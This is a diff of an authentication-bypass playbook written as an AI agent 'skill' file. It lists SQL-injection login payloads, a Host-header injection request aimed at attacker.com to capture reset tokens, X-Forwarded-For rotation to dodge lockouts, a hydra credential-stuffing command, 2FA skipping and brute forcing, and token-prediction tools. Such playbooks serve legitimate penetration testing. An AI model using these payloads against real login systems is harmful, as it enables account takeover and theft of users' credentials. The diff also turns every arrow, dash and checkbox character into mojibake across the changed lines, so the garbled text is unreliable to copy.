@@ -1,10 +1,11 @@
----
+﻿---
 name: authbypass-authentication-flaws
+cwe: [CWE-287]
 description: >-
   Authentication bypass testing playbook. Use when assessing login flows, password reset logic, account recovery, MFA bypass, token predictability, brute-force resistance, and session boundary flaws.
 ---
 
-# SKILL: Authentication Bypass — Expert Attack Playbook
+# SKILL: Authentication Bypass â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Expert authentication bypass techniques. Covers SQL injection-based login bypass, password reset flaws, token predictability, account enumeration, brute force bypass, and multi-factor auth bypass. Distinct from JWT/OAuth (covered in ../jwt-oauth-token-attacks/SKILL.md). Focus on the login mechanism itself.
 
@@ -55,12 +56,12 @@ Classic but still found in legacy systems, custom ORMs, and raw query code:
 -- Basic bypass (admin user assumed first row):
 Username: admin'--
 Password: anything
-→ Query: SELECT * FROM users WHERE user='admin'--' AND pass='anything'
+â†’ Query: SELECT * FROM users WHERE user='admin'--' AND pass='anything'
 
 -- Generic bypass (logs in as first user in DB):
 Username: ' OR '1'='1'--
 Password: anything
-→ Query: SELECT * FROM users WHERE user='' OR '1'='1'--' AND pass='anything'
+â†’ Query: SELECT * FROM users WHERE user='' OR '1'='1'--' AND pass='anything'
 
 -- Blind: does this work?
 Username: ' OR 1=1--
@@ -69,7 +70,7 @@ Username: 1' OR '1'='1'/*
 Username: 1 or 1=1
 ```
 
-**Test each field separately** — only one field may be vulnerable.
+**Test each field separately** â€” only one field may be vulnerable.
 
 ---
 
@@ -90,46 +91,46 @@ Check if reset token is based on:
 
 ### Reset Token Not Expiring
 ```
-1. Request password reset → get token via email
+1. Request password reset â†’ get token via email
 2. Wait 48+ hours (token should expire)
-3. Use old token → does it work?
+3. Use old token â†’ does it work?
 ```
 
 ### Reset Token Reuse
 ```
-1. Request reset → get token T1
+1. Request reset â†’ get token T1
 2. Complete reset with T1
-3. Use T1 again → does it work again?
+3. Use T1 again â†’ does it work again?
 ```
 
 ### Host Header Injection in Reset Email
 When application generates reset URL using `Host` header:
 ```http
 POST /forgot-password HTTP/1.1
-Host: attacker.com           ← inject attacker's domain
+Host: attacker.com           â† inject attacker's domain
 Content-Type: application/x-www-form-urlencoded
 
 email=victim@target.com
 ```
-→ Reset email sent to victim with link pointing to `attacker.com/reset?token=VICTIM_TOKEN`
-→ Victim clicks → token captured by attacker
+â†’ Reset email sent to victim with link pointing to `attacker.com/reset?token=VICTIM_TOKEN`
+â†’ Victim clicks â†’ token captured by attacker
 
 **Test**: Send password reset with modified `Host:`, check email for where reset link points.
 
 ### Password Reset Token in Referer
 ```
-1. Request reset → go to reset URL with token
+1. Request reset â†’ go to reset URL with token
 2. Reset page loads third-party resources (analytics, fonts)
-→ Referer header leaks: https://target.com/reset?token=TOKEN
-→ Third-party server receives token in logs
+â†’ Referer header leaks: https://target.com/reset?token=TOKEN
+â†’ Third-party server receives token in logs
 ```
 
 ### Password Change Without Current Password
 ```
 PUT /api/user/password
 {"new_password": "hacked"}
-→ No current_password field required?
-→ Combine with CSRF for account takeover
+â†’ No current_password field required?
+â†’ Combine with CSRF for account takeover
 ```
 
 ---
@@ -140,32 +141,32 @@ Identifying valid usernames/emails enables targeted attacks:
 
 ### Error Message Difference
 ```
-Invalid username → "User not found"
-Valid username, wrong pass → "Incorrect password"
-→ Enumerate valid accounts
+Invalid username â†’ "User not found"
+Valid username, wrong pass â†’ "Incorrect password"
+â†’ Enumerate valid accounts
 ```
 
 ### Response Time Difference
 ```
-Invalid username → fast response (no DB lookup)
-Valid username → slightly slower (DB lookup + hash comparison)
-→ Timing oracle
+Invalid username â†’ fast response (no DB lookup)
+Valid username â†’ slightly slower (DB lookup + hash comparison)
+â†’ Timing oracle
 ```
 
 ### Password Reset Flow
 ```
 POST /forgot-password {"email": "nonexistent@example.com"}
-→ "If this email exists, we sent a reset link" (proper)
+â†’ "If this email exists, we sent a reset link" (proper)
 vs.
-→ "This email is not registered" (enumeration possible)
+â†’ "This email is not registered" (enumeration possible)
 ```
 
 ### Registration Endpoint
 ```
 POST /register {"email": "victim@example.com"}
-→ "Email already registered" → confirms account exists
+â†’ "Email already registered" â†’ confirms account exists
 vs.
-→ "Verification email sent" for both → no enumeration
+â†’ "Verification email sent" for both â†’ no enumeration
 ```
 
 ---
@@ -174,24 +175,24 @@ vs.
 
 ### Lockout After N Attempts Then Resets
 ```
-Lockout at 10 attempts → try 9 wrong passwords → lock
+Lockout at 10 attempts â†’ try 9 wrong passwords â†’ lock
 Wait for reset period (usually 30 min or 1 hour)
-→ Try 9 more → repeat → no permanent lockout
+â†’ Try 9 more â†’ repeat â†’ no permanent lockout
 ```
 
 ### IP-Based Lockout Bypass
 ```
-X-Forwarded-For: 1.1.1.1       ← change each request
+X-Forwarded-For: 1.1.1.1       â† change each request
 X-Real-IP: 2.2.2.2
 Rotate through IPs in header
 ```
 
 ### Username Cycling vs Password Cycling
 ```
-Normal brute: try many passwords for one user → lock
+Normal brute: try many passwords for one user â†’ lock
 Reverse brute: try ONE password for many users
-→ "password123" against all users → find those with weak password
-→ No single account locked out
+â†’ "password123" against all users â†’ find those with weak password
+â†’ No single account locked out
 ```
 
 ### Credential Stuffing
@@ -207,18 +208,18 @@ hydra -C credentials.txt https-post-form://target.com/login:"username=^USER^&pas
 
 ### Session Cookie Before 2FA Completion
 ```
-Flow: Login (password correct) → redirect to 2FA page → enter code
+Flow: Login (password correct) â†’ redirect to 2FA page â†’ enter code
 Attack: After password step, session cookie is set but 2FA not yet checked.
-→ Use session cookie to directly access /dashboard
-→ Skip 2FA page entirely
+â†’ Use session cookie to directly access /dashboard
+â†’ Skip 2FA page entirely
 ```
 
 ### 2FA Code Brute Force
 ```
 4-6 digit TOTP codes = 1,000,000 possibilities max
 If no lockout on 2FA step:
-→ Brute force all codes (tool: Burp Intruder, sequential)
-→ TOTP windows: 30-second window, some accept previous/next window
+â†’ Brute force all codes (tool: Burp Intruder, sequential)
+â†’ TOTP windows: 30-second window, some accept previous/next window
 ```
 
 ### 2FA on Critical Actions Not On Login
@@ -226,23 +227,23 @@ If no lockout on 2FA step:
 Login doesn't require 2FA, but:
 DELETE /account or POST /transfer requires 2FA
 Attack: Is 2FA checked on those actions or only on login?
-→ If only login: log in once → no 2FA needing verification for actions
+â†’ If only login: log in once â†’ no 2FA needing verification for actions
 ```
 
 ### 2FA Backup Code Abuse
 ```
 Generate backup codes (usually 8-10 single-use)
 Test: 
-→ Are backup codes rate-limited?
-→ Can backup codes be used multiple times?
-→ Short codes (6-8 chars)? Brute-force if no rate limit
+â†’ Are backup codes rate-limited?
+â†’ Can backup codes be used multiple times?
+â†’ Short codes (6-8 chars)? Brute-force if no rate limit
 ```
 
 ### 2FA Code Reuse
 ```
 TOTP codes valid for one use
-→ Use same TOTP code twice → does second use work?
-→ Replay attack if server doesn't track used codes
+â†’ Use same TOTP code twice â†’ does second use work?
+â†’ Replay attack if server doesn't track used codes
 ```
 
 ---
@@ -254,41 +255,41 @@ TOTP codes valid for one use
 1. Create account at attacker-controlled OAuth provider
 2. Set email claim = victim@target.com
 3. Link/login via that provider
-→ If server trusts email claim without verification → account merge/takeover
+â†’ If server trusts email claim without verification â†’ account merge/takeover
 ```
 
 ### Password Doesn't Apply After SSO Link
 ```
 1. User links Google SSO
 2. User forgets password (account has no password set after SSO only)
-3. "Forgot Password" flow → resets password even for SSO-only accounts?  
-→ Can set password → now bypass SSO → direct login
+3. "Forgot Password" flow â†’ resets password even for SSO-only accounts?  
+â†’ Can set password â†’ now bypass SSO â†’ direct login
 ```
 
 ---
 
 ## 7. USERNAME / PASSWORD FIELD MANIPULATION
 
-### Long Password DoS → Bypass
+### Long Password DoS â†’ Bypass
 ```
 Some apps hash passwords before sending to database.
-bcrypt has 72-byte limit — input beyond 72 bytes is ignored.
+bcrypt has 72-byte limit â€” input beyond 72 bytes is ignored.
 Attack: 
-→ Register with password "A"*100
-→ Login with password "A"*72 → same hash → works
-→ Login with "A"*71 + "totally different" → if truncation → same hash if first 72 chars match
+â†’ Register with password "A"*100
+â†’ Login with password "A"*72 â†’ same hash â†’ works
+â†’ Login with "A"*71 + "totally different" â†’ if truncation â†’ same hash if first 72 chars match
 ```
 
 ### Null Byte in Username
 ```
 username=admin%00 vs username=admin
-→ Null byte truncation in some string comparisons
-→ "admin\0attacker" = "admin" in C-string comparison
+â†’ Null byte truncation in some string comparisons
+â†’ "admin\0attacker" = "admin" in C-string comparison
 ```
 
 ### Unicode Normalization
 ```
-Username: "ⓢcott" → normalizes to "scott" → impersonates "scott"
+Username: "â“¢cott" â†’ normalizes to "scott" â†’ impersonates "scott"
 Username: "admin" (various Unicode homoglyphs for letters a,d,m,i,n)
 ```
 
@@ -298,25 +299,25 @@ Username: "admin" (various Unicode homoglyphs for letters a,d,m,i,n)
 
 ### Session Not Invalidated on Logout
 ```
-1. Log in → capture session cookie
+1. Log in â†’ capture session cookie
 2. Log out
-3. Replay captured session cookie → still valid?
-→ Session not server-side invalidated
+3. Replay captured session cookie â†’ still valid?
+â†’ Session not server-side invalidated
 ```
 
 ### Session Not Regenerated on Privilege Change
 ```
-1. Log in as low priv → get session cookie
+1. Log in as low priv â†’ get session cookie
 2. Admin upgrades your role
 3. Old session cookie now has admin access?
-→ Session not regenerated → old token inherits new privileges
+â†’ Session not regenerated â†’ old token inherits new privileges
 ```
 
 ### Predictable Session Tokens
 ```
-Token: base64(userid+timestamp) → reversible
-Token: sequential integers → session ID= your_session_id -/+ small number
-Token: short random (32-bit entropy) → brute-forceable
+Token: base64(userid+timestamp) â†’ reversible
+Token: sequential integers â†’ session ID= your_session_id -/+ small number
+Token: short random (32-bit entropy) â†’ brute-forceable
 ```
 
 ---
@@ -324,17 +325,17 @@ Token: short random (32-bit entropy) → brute-forceable
 ## 9. AUTHENTICATION TESTING CHECKLIST
 
 ```
-□ Try SQL injection on login fields (' OR 1=1--)
-□ Test password reset: predict token, host header injection, Referer leak
-□ Test account enumeration via error messages / timing
-□ Check 2FA: skip step (direct URL), brute force codes, reuse codes
-□ Test brute force protections: X-Forwarded-For bypass, reverse brute
-□ Check session invalidation on logout
-□ Check session regeneration after privilege change
-□ Test password change requiring current password  
-□ Test long passwords (bcrypt 72-byte truncation)
-□ OAuth/SSO: test email claim trust, password set after SSO
-□ Check remember_me tokens: how long, revocable, predictable?
+â–¡ Try SQL injection on login fields (' OR 1=1--)
+â–¡ Test password reset: predict token, host header injection, Referer leak
+â–¡ Test account enumeration via error messages / timing
+â–¡ Check 2FA: skip step (direct URL), brute force codes, reuse codes
+â–¡ Test brute force protections: X-Forwarded-For bypass, reverse brute
+â–¡ Check session invalidation on logout
+â–¡ Check session regeneration after privilege change
+â–¡ Test password change requiring current password  
+â–¡ Test long passwords (bcrypt 72-byte truncation)
+â–¡ OAuth/SSO: test email claim trust, password set after SSO
+â–¡ Check remember_me tokens: how long, revocable, predictable?
 ```
 
 ---
@@ -350,8 +351,8 @@ Token: short random (32-bit entropy) → brute-forceable
 | 5 | No token expiration | Token remains valid indefinitely |
 | 6 | Token reuse | Same token works multiple times |
 | 7 | Short/brute-forceable token | 4-6 digit numeric code without rate limiting |
-| 8 | Password reset via host header | `Host: attacker.com` → reset link sent with attacker's domain |
-| 9 | Registration overwrites existing account | Register with same email → overwrites password |
+| 8 | Password reset via host header | `Host: attacker.com` â†’ reset link sent with attacker's domain |
+| 9 | Registration overwrites existing account | Register with same email â†’ overwrites password |
 | 10 | Step skip (frontend only) | Jump directly to "set new password" step via URL |
 | 11 | Response manipulation | Change `{"status":"fail"}` to `{"status":"success"}` in proxy |
 | 12 | Verification code in response | SMS/email code returned in API response |
@@ -378,8 +379,8 @@ Token: short random (32-bit entropy) → brute-forceable
 | 4 | Captcha not bound to session | Use captcha solved in session A for session B |
 | 5 | Server-side validation missing | Captcha checked client-side only |
 | 6 | Response manipulation | Intercept and change response to bypass |
-| 7 | Change request method | POST→GET or vice versa may skip captcha check |
-| 8 | JSON content-type | Switch from form to JSON — captcha handler may not process |
+| 7 | Change request method | POSTâ†’GET or vice versa may skip captcha check |
+| 8 | JSON content-type | Switch from form to JSON â€” captcha handler may not process |
 | 9 | OCR bypass | Simple captchas solvable with tesseract/ML |
 | 10 | Audio captcha weakness | Audio often simpler than visual |
 | 11 | SMS code in response | Verification code returned in API response body |
@@ -395,9 +396,9 @@ Token: short random (32-bit entropy) → brute-forceable
 
 ---
 
-## 12. INSECURE RANDOMNESS — TOKEN PREDICTION
+## 12. INSECURE RANDOMNESS â€” TOKEN PREDICTION
 
-### UUID v1 (Time-Based — Predictable!)
+### UUID v1 (Time-Based â€” Predictable!)
 
 ```
 UUID v1 format: timestamp-clock_seq-node(MAC)
@@ -410,8 +411,8 @@ UUID v1 format: timestamp-clock_seq-node(MAC)
 
 ```
 ObjectId = 4-byte timestamp + 5-byte random + 3-byte counter
-# First 4 bytes = Unix timestamp → creation time leaked
-# Counter is sequential → adjacent ObjectIds predictable
+# First 4 bytes = Unix timestamp â†’ creation time leaked
+# Counter is sequential â†’ adjacent ObjectIds predictable
 # If you know one ObjectId, nearby ones are calculable
 ```
 
@@ -430,12 +431,12 @@ uniqid() = hex(microtime)
 # mt_rand() uses Mersenne Twister PRNG
 # After observing ~624 outputs, full internal state is recoverable
 # Tool: openwall/php_mt_seed
-# Feed known outputs → recover seed → predict all future values
+# Feed known outputs â†’ recover seed â†’ predict all future values
 ```
 
 ### Tools
 
-- `guidtool` — UUID v1 reconstruction
-- `AethliosIK/reset-tolkien` — Automated token prediction for password resets
-- `openwall/php_mt_seed` — PHP mt_rand seed recovery
-- `sandwich` — Token timestamp analysis
+- `guidtool` â€” UUID v1 reconstruction
+- `AethliosIK/reset-tolkien` â€” Automated token prediction for password resets
+- `openwall/php_mt_seed` â€” PHP mt_rand seed recovery
+- `sandwich` â€” Token timestamp analysis
